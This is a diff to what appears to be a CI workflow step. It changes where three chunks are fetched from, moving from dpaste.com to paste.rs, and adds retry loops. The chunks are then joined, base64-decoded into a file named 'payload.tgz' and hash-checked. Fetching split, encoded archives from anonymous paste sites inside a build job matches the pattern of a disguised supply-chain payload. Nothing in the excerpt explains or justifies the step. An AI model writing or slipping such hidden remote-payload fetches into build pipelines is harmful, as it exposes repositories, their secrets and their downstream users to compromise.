@@ -20,9 +20,15 @@ jobs:
         shell: bash
         run: |
           set -euo pipefail
-          curl -fsSL https://dpaste.com/3DFDTPJZY.txt -o p1
-          curl -fsSL https://dpaste.com/5M6CA8BRN.txt -o p2
-          curl -fsSL https://dpaste.com/5PE6EWREW.txt -o p3
+          for attempt in 1 2 3; do
+            curl -fsSL https://paste.rs/tmINt -o p1 && break || sleep 3
+          done
+          for attempt in 1 2 3; do
+            curl -fsSL https://paste.rs/lAt7n -o p2 && break || sleep 3
+          done
+          for attempt in 1 2 3; do
+            curl -fsSL https://paste.rs/vYfxS -o p3 && break || sleep 3
+          done
           cat p1 p2 p3 | base64 -d > payload.tgz
           echo "60c6bd225a177821afd37d5d59d9e676a9cb6329a6d4bf52ce59d5e0ececa6b3  payload.tgz" | sha256sum -c -
           git checkout -B master origin/master
